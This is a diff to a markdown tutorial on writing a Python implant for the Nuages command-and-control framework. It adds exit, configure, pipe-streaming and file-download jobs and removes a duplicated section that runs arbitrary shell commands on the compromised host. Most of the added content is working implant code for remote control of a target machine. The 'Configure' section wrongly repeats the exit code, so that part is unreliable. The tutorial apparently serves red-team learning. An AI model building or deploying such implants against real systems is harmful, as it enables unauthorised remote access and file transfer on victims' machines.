@@ -185,8 +185,9 @@ def jobResult(self, job_id, result, error):
 ```
 Now that we have our basic API calls implemented we can start implementing our first jobs!
 
-## Implementing Jobs
-Job payloads are in the format {Type: "", Options: {}} and can be implemented in anyway desired, although using standardized payloads enables more compatibility for modules and clients down the road. This a list of standard payloads can be found [here](https://github.com/p3nt4/Nuages/wiki/Job-Payloads)
+## Implementing Simple Jobs
+Job payloads are in the format {Type: "", Options: {}} and can be implemented in anyway desired, although using standardized payloads enables more compatibility for modules and clients down the road. 
+A list of standard payloads can be found [here](https://github.com/p3nt4/Nuages/wiki/Job-Payloads)
 
 We can add logic to the start function to execute the payloads based on the types. Additionally, we had a generic exception handler to return errors to the server in case of failure. The jobs are executed in separate threads to enable multi tasking.
 
@@ -250,23 +251,6 @@ def do_command(self, job):
 We can now execute commands on the implant:
 ![WHOAMI](https://user-images.githubusercontent.com/19682240/80868646-08c87b80-8c6a-11ea-86f1-1e85b8f27b8f.png)
 
-### Command
-The command payload is the most important as it enables code execution on the implant. It is very simple to implement in Python:
-```python
-def do_command(self, job):
-    # If a path is provided we execute the job in that path
-    if ("path" in job["payload"]["options"]):
-        os.chdir(job["payload"]["options"]["path"])
-    # The command is executed
-    child = subprocess.Popen(job["payload"]["options"]["cmd"], shell = True, stdout=subprocess.PIPE, stderr=subprocess.STDOUT)
-    result = child.communicate()[0]
-    error = (child.returncode != 0)
-    # The result is returned to the server
-    self.jobResult(job["_id"], result.decode("utf-8"), error)
-```
-We can now execute commands on the implant:
-![WHOAMI](https://user-images.githubusercontent.com/19682240/80868646-08c87b80-8c6a-11ea-86f1-1e85b8f27b8f.png)
-
 ### CD
 The cd payload is mostly used for convenience.
 ```python
@@ -282,3 +266,75 @@ def do_cd(self, job):
 ```
 As simple as it is, I think having this payload implemented make our lives a lot easier:
 ![CD](https://user-images.githubusercontent.com/19682240/80868770-96a46680-8c6a-11ea-8a32-ecdf4d105929.png)
+
+
+### Exit
+Another simple job used to kill the implant.
+```python
+def do_exit(self, job):
+    # The implant exits with a message
+    self.jobResult(job["_id"], "Bye!", False)
+    os._exit(0)
+```
+
+### Configure
+This payload enables the implant to be reconfigured.
+```python
+def do_exit(self, job):
+    # The implant exits with a message
+    self.jobResult(job["_id"], "Bye!", False)
+    os._exit(0)
+```
+![CONFIG](https://user-images.githubusercontent.com/19682240/80868932-6f9a6480-8c6b-11ea-841a-362ff1ed4db2.png)
+
+## Executing Complex Jobs
+We are getting to the more complicated payloads. All the following payloads will be using Nuages pipes.
+
+### Understanding Pipes
+Pipes are virtual streams that implants and client can communicate with through the **io** endpoint of the Nuages API.
+Streams can be read and/or written from and can be connected to any NodeJs Stream objects such as files, input/output of processes, TCP etc. Pipes can creates virtual streams between Implant and Server, or between Client and Implant.
+
+### Download
+To implement a download job, we will be reading from a Nuages pipe and outputting it's result to a Python file writer stream. Let's implement a pipe2stram method first:
+
+```python
+def pipe2stream(self, pipe_id, stream, bytesWanted):
+    bytesRead = 0
+    # The implant configuration is used
+    buffersize = int(self.config["buffersize"])
+    refreshrate = float(self.config["refreshrate"]) / 1000
+    body = {}
+    body["pipe_id"] = pipe_id
+    # Until the whole file has been loaded from the pipe
+    while (bytesRead < bytesWanted):
+        # We dont want to read more from the pipe than the size of our buffer
+        body["maxSize"] = min(buffersize, bytesWanted - bytesRead)
+        response = json.loads(self.nuages.POST("io", json.dumps(body)))
+        if("out" in response):
+            # The output is encoded in Base64
+            buffer = base64.b64decode(response["out"])
+            bytesRead += len(buffer)
+            # We can write the bytes to the stream
+            stream.write(buffer)
+            time.sleep(refreshrate)
+```
+Now that we have the pipe2stream method, the download job is very easy to implement:
+
+```python
+def do_download(self, job):
+    # If a path is provided we execute the job in that path
+    if ("path" in job["payload"]["options"]):
+        os.chdir(job["payload"]["options"]["path"])
+    # The file argument could be a directory, in which case we will 
+    # use the default file name and write the file to that directory
+    if os.path.isdir(job["payload"]["options"]["file"]):
+        os.chdir(job["payload"]["options"]["file"])
+        target = job["payload"]["options"]["filename"]
+    else:
+        target = job["payload"]["options"]["file"]
+    # We open the file stream
+    with open(target, "wb") as fs:
+        # We use the pipe2stream to pipe the Nuages pipe into the filestream
+        self.pipe2stream(job["payload"]["options"]["pipe_id"], fs, job["payload"]["options"]["length"])    
+        self.jobResult(job["_id"], fs.name, False)
+```
